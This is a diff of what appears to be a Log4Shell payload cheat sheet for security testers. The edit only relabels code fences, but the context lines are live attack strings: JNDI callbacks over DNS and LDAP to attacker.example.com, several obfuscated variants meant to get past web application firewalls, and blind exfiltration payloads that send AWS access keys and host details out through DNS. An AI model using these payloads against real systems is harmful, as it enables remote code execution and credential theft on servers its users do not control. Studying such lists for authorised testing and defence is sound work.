@@ -40,7 +40,7 @@ statement.
 
 ### Basic
 
-```
+```text
 ${jndi:dns://UNIQUE_ID.attacker.example.com}
 ${jndi:ldap://UNIQUE_ID.attacker.example.com/a}
 ```
@@ -49,7 +49,7 @@ Use unique ID per injection point to correlate callbacks.
 
 ### WAF Bypass Patterns
 
-```
+```text
 ${${lower:j}ndi:${lower:l}dap://attacker.example.com/a}
 ${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.example.com/a}
 ${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//attacker.example.com/a}
@@ -60,7 +60,7 @@ ${j${${:-l}${:-o}${:-w}${:-e}${:-r}:n}di:ldap://attacker.example.com/a}
 
 ### Env Variable Exfiltration (Blind)
 
-```
+```text
 ${jndi:dns://${env:AWS_ACCESS_KEY_ID}.attacker.example.com}
 ${jndi:dns://${env:HOSTNAME}.attacker.example.com}
 ${jndi:dns://${sys:java.version}.attacker.example.com}
